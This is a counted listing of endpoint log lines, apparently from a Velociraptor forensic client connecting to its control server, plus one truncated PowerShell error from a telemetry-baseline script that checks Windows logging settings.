+      1  line in 4688\r\n== PowerShell logging\r\n== NTLM auditing\r\n== Event log sizes and channels\r\n== Sysmon\r\n"}},{"name":"StdErr","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"Invoke-WebRequest : The underlying connection was closed: An unexpected error occurred on a send.\r\nAt C:\\ProgramData\\MizanChain\\telemetry-baseline.ps1:181 char:5\r\n+     Invoke-WebRequest '
+      1 Line FROM {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T04:24:09Z"}
+      1 )lhttps://velociraptor-client.agenticir.si/
+      1 {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 595.9
+      1 {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 563.7
+      1 {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T04:24:19Z"}
+      1 {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T04:24:07Z"}
+      1 {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T04:24:06Z"}
+      1 {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T04:20:44Z"}
+      1 {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T04:20:43Z"}
+      1 {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T04:18:40Z"}
+      1 {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T04:16:38Z"}
+      1 {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T04:14:38Z"}
+      1 {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T04:14:36Z"}
+      1 {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T04:12:38Z"}
+      1 {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T04:12:34Z"}
+      1 {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T04:08:30Z"}
+      1 {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T04:06:33Z"}
+      1 {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T04:06:29Z"}
+      1 {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T04:04:29Z"}
+      1 {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T04:04:27Z"}
+      1 {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T03:58:23Z"}
+      1 {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T03:58:20Z"}
